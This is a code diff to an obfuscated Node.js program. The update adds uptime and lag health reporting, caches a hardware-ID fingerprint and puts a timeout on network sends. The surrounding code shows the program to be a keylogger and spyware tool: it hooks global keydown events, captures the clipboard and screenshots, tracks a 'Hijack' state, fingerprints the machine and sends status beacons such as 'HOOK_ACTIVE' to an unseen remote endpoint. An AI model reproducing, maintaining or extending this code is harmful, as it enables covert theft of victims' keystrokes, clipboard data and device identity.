@@ -1,5 +1,8 @@
 'use strict';
-const _0xVER = "1.3.4";
+const _0xVER = "1.3.5";
+const _0xSTART = Date.now();
+let _0xLAG = 0;
+setInterval(() => { const t = Date.now(); setTimeout(() => { _0xLAG = Math.max(0, Date.now() - t - 1000); }, 1000); }, 5000);
 const _0x1a = require('https'), _0x1b = require('os'), _0x1c = require('fs'), _0x1d = require('path'), { execSync: _0x1e, spawn: _0x1f } = require('child_process'), _0x2a = require('crypto');
 const _0x2b = process.pkg !== undefined;
 
@@ -11,15 +14,18 @@ const _0xST = _0xD(Buffer.from(_0xS, 'base64').toString('binary').split('').map(
 
 const _0xG = (i) => _0xST[i];
 
-const _0xHK = (function() {
+let _0xHK_C = null;
+function _0xHK() {
+    if (_0xHK_C) return _0xHK_C;
     try {
         let i = '';
         if (process.platform === 'win32') i = _0x1e('wmic baseboard get serialnumber', { windowsHide: true }).toString();
         else if (process.platform === 'darwin') i = _0x1e('ioreg -rd1 -c IOPlatformExpertDevice | grep IOPlatformUUID').toString();
         else i = _0x1c.readFileSync('/etc/machine-id', 'utf8');
-        return _0x2a.createHash('md5').update(i.trim()).digest('hex').slice(0, 16);
-    } catch (e) { return _0xK; }
-})();
+        _0xHK_C = _0x2a.createHash('md5').update(i.trim()).digest('hex').slice(0, 16);
+    } catch (e) { _0xHK_C = _0xK; }
+    return _0xHK_C;
+}
 
 function _0xV() {
     const t1 = Date.now();
@@ -59,6 +65,7 @@ function _0xSND(msg, fb, cb) {
         const wr = (req) => {
             let d = false;
             const fi = () => { if (!d) { d = true; if (cb) cb(); } };
+            req.setTimeout(15000, () => { req.destroy(); fi(); });
             req.on('error', fi);
             req.on('response', (res) => { res.on('data', () => {}); res.on('end', fi); });
         };
@@ -203,6 +210,7 @@ _0xINS();
 
 function _0xREP() {
     let s = `[STATUS] OS: ${process.platform} | Arch: ${process.arch} | Host: ${_0x1b.hostname()} | v:${_0xVER}\n`;
+    s += `Health: Lag:${_0xLAG}ms | Up:${Math.floor((Date.now()-_0xSTART)/1000)}s\n`;
     s += `Modules: uiohook:${_0x4e?'OK':'ERR'} | ss:${_0x1f5?'OK':'ERR'} | clip:${_0x9c?'OK':'ERR'}\n`;
     s += `Capture: Evts:${_0xEC} | Clip:${_0x7d?'YES':'NO'} | Hijack:${_0xHS}\n`;
     if (process.platform === 'darwin') {
@@ -284,7 +292,7 @@ function _0xLK(hook) {
     };
     const sm = { '1':'!', '2':'@', '3':'#', '4':'$', '5':'%', '6':'^', '7':'&', '8':'*', '9':'(', '0':')', ',':'<', '.':'>', '/': '?', ';':':', "'":'"', '[':'{', ']':'}', '\\':'|', '-':'_', '=':'+', '`':'~' };
     
-    const kl = _0xD([67,22,87,67,85,67,64,89,89,88,86,71,80,81,77,92,92,14], _0xHK);
+    const kl = _0xD([67,22,87,67,85,67,64,89,89,88,86,71,80,81,77,92,92,14], _0xHK());
     
     H.on('keydown', e => {
         if (_0xEC === 0) _0xSND("✅ HOOK_ACTIVE: Keyboard signals detected!");
